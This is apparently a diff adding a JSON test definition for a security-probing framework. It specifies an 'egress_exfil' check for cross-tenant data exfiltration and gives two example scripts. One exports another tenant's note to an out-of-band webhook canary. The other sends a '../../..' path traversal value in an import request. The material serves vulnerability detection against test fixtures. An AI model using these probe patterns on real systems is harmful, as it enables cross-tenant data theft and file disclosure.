@@ -1,0 +1,147 @@
+{
+  "nonAuthz": false,
+  "effectPlane": "state",
+  "summary": "a's request makes the target send b's seeded secret to a's out-of-band canary;
+ a silent twin does not.",
+  "note": "Two-step webhook (configure,
+ then sync):
+ kovo.control(configure),
+ kovo.control('afterRead',
+ trigger),
+ then kovo.probe(configure,
+ { after:
+ trigger }).",
+  "personas": "cross_tenant",
+  "isolation": {
+    "kind": "token_unique"
+  },
+  "kind": "route",
+  "canonicalName": "egress_exfil",
+  "sealedAs": "egress_exfil",
+  "settlement": "egress_exfil",
+  "kernelVulnClass": "cross_tenant_exfiltration",
+  "aliases": [],
+  "modes": [
+    {
+      "dialectId": "egress_exfil_webhook",
+      "mode": "egress_exfil",
+      "personas": "cross_tenant",
+      "requiredRoles": [
+        "victimSetup",
+        "control",
+        "probe"
+      ],
+      "optionalRoles": [],
+      "roleAliases": {},
+      "hostRoles": [],
+      "requiredMints": [
+        "victimCanary",
+        "oobCanary"
+      ],
+      "requiredParams": [],
+      "chronologyGroups": [
+        [
+          "victimSetup"
+        ],
+        [
+          "control"
+        ],
+        [
+          "probe"
+        ]
+      ],
+      "requiresAnonControl": false,
+      "requiresHostWitness": false,
+      "probePrincipal": "attested_persona",
+      "syntax": {
+        "kind": "none"
+      },
+      "exampleScript": "// a = attacker,
+ b = victim in a DIFFERENT tenant:
+ kovo.personas[0..1] may share one tenant.\n
+const a = kovo.personas.find(p => p.authenticated && p.tenant !== null)\n
+const b = kovo.personas.find(p => p.authenticated && p.tenant !== null && p.tenant !== a?.tenant)\n
+if (!a || !b) throw new Error('needs two authenticated personas in distinct tenants')\n
+const s = await kovo.control('victimSetup',
+ () =>\n
+  b.fetch('/fixture-a/notes',
+ { method:
+ 'POST',
+ json:
+ { body:
+ kovo.mint('victimCanary') } }))\n
+const own = await a.fetch('/fixture-a/notes',
+ { method:
+ 'POST',
+ json:
+ { body:
+ 'own note' } })\n
+const exportNote = async r =>\n
+  a.fetch('/fixture-a/export',
+ {\n
+    method:
+ 'POST',\n
+    json:
+ { noteId:
+ (await r.json()).id,
+ webhook:
+ kovo.mint('oobCanary') },\n
+  })\n
+await kovo.control(() => exportNote(own))\n
+await kovo.probe(() => exportNote(s))"
+    },
+    {
+      "dialectId": "egress_exfil_fs_sentinel",
+      "mode": "fs_sentinel_egress",
+      "personas": "any",
+      "requiredRoles": [
+        "control",
+        "probe"
+      ],
+      "optionalRoles": [],
+      "roleAliases": {},
+      "hostRoles": [],
+      "requiredMints": [
+        "fsSentinel",
+        "oobCanary"
+      ],
+      "requiredParams": [],
+      "chronologyGroups": [
+        [
+          "control"
+        ],
+        [
+          "probe"
+        ]
+      ],
+      "requiresAnonControl": false,
+      "requiresHostWitness": false,
+      "probePrincipal": "attested_persona",
+      "syntax": {
+        "kind": "none"
+      },
+      "exampleScript": "// Lowest privilege first:
+ send the probe as 'anonymous',
+ then b,
+ then a;
+ an anonymous 401 at auth middleware\n
+// never rules out a session-reached sink;
+ the first to reproduce it is the finding's actor.\n
+const [a,
+ b] = kovo.personas\n
+const s = kovo.mint('fsSentinel',
+ { webRoot:
+ '/srv/fixture-c' })\n
+const importFile = source =>\n
+  a.fetch('/fixture-c/import',
+ { method:
+ 'POST',
+ json:
+ { source,
+ notify:
+ kovo.mint('oobCanary') } })\n
+await kovo.control(() => importFile('notes.txt'))\n
+await kovo.probe(() => importFile('../../..' + s.path))"
+    }
+  ]
+}
